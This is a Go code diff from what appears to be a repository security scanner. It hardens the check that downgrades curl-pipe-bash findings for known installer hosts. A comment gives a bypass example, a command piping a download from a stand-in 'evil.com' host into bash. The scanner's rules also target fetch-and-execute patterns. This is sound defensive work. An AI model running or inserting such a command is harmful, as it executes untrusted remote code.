@@ -117,10 +117,13 @@ func Run(ctx context.Context, repo *fetch.Repo, opts scan.Options, out chan<- sc
 					// Piping a download from an official toolchain installer host
 					// (rustup, deno, uv, …) is the canonical install command, in
 					// notebooks and scripts alike — INFO, never verdict-escalating.
-					// Any other host keeps full severity, so a malicious cell that
-					// pipes an untrusted URL into a shell still escalates.
+					// Every URL in every match on the line must come from a known
+					// installer host; any other host keeps full severity, so a
+					// malicious cell that pipes an untrusted URL into a shell —
+					// or mentions a known host before the real download target —
+					// still escalates.
 					if (p.ruleID == "sc-curl-pipe-bash" || p.ruleID == "sc-wget-pipe-bash") &&
-						isKnownInstallerPipe(p.re.FindString(line)) {
+						isKnownInstallerPipe(line, p.re) {
 						sev = scan.SevInfo
 					}
 					out <- scan.Finding{
@@ -234,14 +237,27 @@ var knownInstallerHosts = map[string]bool{
 // installerURLPattern matches an http(s) URL and captures its host.
 var installerURLPattern = regexp.MustCompile(`https?://([^/'"\s|]+)`)
 
-// isKnownInstallerPipe reports whether the matched curl|sh / wget|sh segment
-// pipes a download from a known toolchain installer host.
-func isKnownInstallerPipe(matchedSegment string) bool {
-	m := installerURLPattern.FindStringSubmatch(matchedSegment)
-	if m == nil {
+// isKnownInstallerPipe reports whether every URL in every rule match on the
+// line pipes from a known toolchain installer host. All matches and all URLs
+// within each matched segment are inspected — not just the first — so a
+// command that mentions a known installer host before the actual download
+// target (e.g. curl -e https://sh.rustup.rs https://evil.com/x | bash) is
+// never downgraded. A line with no URL at all keeps the rule's severity.
+func isKnownInstallerPipe(line string, ruleRE *regexp.Regexp) bool {
+	matches := ruleRE.FindAllString(line, -1)
+	if len(matches) == 0 {
 		return false
 	}
-	return knownInstallerHosts[strings.ToLower(m[1])]
+	found := false
+	for _, seg := range matches {
+		for _, m := range installerURLPattern.FindAllStringSubmatch(seg, -1) {
+			found = true
+			if !knownInstallerHosts[strings.ToLower(m[1])] {
+				return false
+			}
+		}
+	}
+	return found
 }
 
 // checkTyposquatsWithDictRules parses dependency names from package.json and requirements.txt
